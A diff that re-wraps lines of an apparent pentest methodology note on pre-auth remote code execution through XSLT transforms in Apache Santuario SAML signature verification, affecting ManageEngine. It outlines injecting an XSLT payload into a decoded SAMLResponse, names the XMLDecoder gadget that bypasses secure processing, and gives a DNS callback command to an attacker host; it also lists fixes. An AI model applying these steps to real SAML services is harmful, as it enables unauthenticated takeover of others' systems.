@@ -2,11 +2,17 @@
 
 ## Overview
 
-W3C XML Signature permits XSLT transforms in verification pipeline. In Apache Santuario, attacker SAML with XSLT transform executes code **during signature verification** — before signature validated → pre-auth RCE on affected configs.
+W3C XML Signature permits XSLT transforms in verification pipeline. In Apache
+Santuario, attacker SAML with XSLT transform executes code **during signature
+verification** — before signature validated → pre-auth RCE on affected configs.
 
-CVE-2014-0107 bypass: `xalan:content-handler=com.sun.beans.decoder.DocumentHandler` routes XSLT output to `XMLDecoder.readObject()` — Java deserialization gadget — bypassing `secure-processing`.
+CVE-2014-0107 bypass:
+`xalan:content-handler=com.sun.beans.decoder.DocumentHandler` routes XSLT output
+to `XMLDecoder.readObject()` — Java deserialization gadget — bypassing
+`secure-processing`.
 
-Affects: ManageEngine (CVE-2022-47966), any Java app using Apache Santuario without `secureValidation`.
+Affects: ManageEngine (CVE-2022-47966), any Java app using Apache Santuario
+without `secureValidation`.
 
 ## Indicators of Vulnerability
 
@@ -14,7 +20,8 @@ Affects: ManageEngine (CVE-2022-47966), any Java app using Apache Santuario with
 - Apache Santuario below 2.3.0, or `secureValidation` not configured
 - ManageEngine product with pre-October 2022 patches
 - SAML SP doesn't configure `secure-processing` on XSLT transformer
-- XSLT transforms in `CipherReference`, `KeyInfo/RetrievalMethod`, or XML Signature `References` not rejected
+- XSLT transforms in `CipherReference`, `KeyInfo/RetrievalMethod`, or XML
+  Signature `References` not rejected
 
 ## Exploitation Methodology
 
@@ -33,7 +40,8 @@ XSLT injection locations with different pre/post-auth requirements:
 2. Base64-decode `SAMLResponse` parameter.
 3. Inject XSLT transform payload into applicable location.
 4. Re-encode and forward.
-5. If vulnerable, XSLT executes during signature verification — before any validation of authenticity.
+5. If vulnerable, XSLT executes during signature verification — before any
+   validation of authenticity.
 
 ## Example Requests and Responses
 
@@ -114,15 +122,27 @@ XMLSignature.setSignatureAlgorithmThrottle(true);
 
 ## Validation
 
-- Use DNS callback payload (`nslookup attacker.example.com`) to confirm XSLT execution without full reverse shell.
-- Demonstrate pre-auth impact by sending crafted SAML without valid user session.
-- Confirm execution before signature validation by using entirely unsigned/invalid SAML response — if payload executes, injection fires during verification pipeline.
+- Use DNS callback payload (`nslookup attacker.example.com`) to confirm XSLT
+  execution without full reverse shell.
+- Demonstrate pre-auth impact by sending crafted SAML without valid user
+  session.
+- Confirm execution before signature validation by using entirely
+  unsigned/invalid SAML response — if payload executes, injection fires during
+  verification pipeline.
 
 ## Key Takeaways
 
-- XSLT transforms permitted by W3C XML Signature spec but are significant attack surface — must be disabled in SAML processing pipelines.
-- CVE-2014-0107: `xalan:content-handler=com.sun.beans.decoder.DocumentHandler` routes XSLT output to `XMLDecoder` — known Java deserialization RCE gadget — bypassing `secure-processing`.
-- `CipherReference` vector is pre-auth on affected ManageEngine versions — no session or credentials required.
-- SAML signature verification occurs after XSLT transforms applied — transforms execute before signature validated → unsigned attacker-supplied SAML is dangerous.
-- Affected: Apache Santuario below 2.3.0 without `secureValidation`; ManageEngine products using pre-October 2022 xmlsec.
-- Fix: update to 2.3.0+, enable `secureValidation`, configure `secure-processing` on all XSLT transformers in SAML processing.
+- XSLT transforms permitted by W3C XML Signature spec but are significant attack
+  surface — must be disabled in SAML processing pipelines.
+- CVE-2014-0107: `xalan:content-handler=com.sun.beans.decoder.DocumentHandler`
+  routes XSLT output to `XMLDecoder` — known Java deserialization RCE gadget —
+  bypassing `secure-processing`.
+- `CipherReference` vector is pre-auth on affected ManageEngine versions — no
+  session or credentials required.
+- SAML signature verification occurs after XSLT transforms applied — transforms
+  execute before signature validated → unsigned attacker-supplied SAML is
+  dangerous.
+- Affected: Apache Santuario below 2.3.0 without `secureValidation`;
+  ManageEngine products using pre-October 2022 xmlsec.
+- Fix: update to 2.3.0+, enable `secureValidation`, configure
+  `secure-processing` on all XSLT transformers in SAML processing.
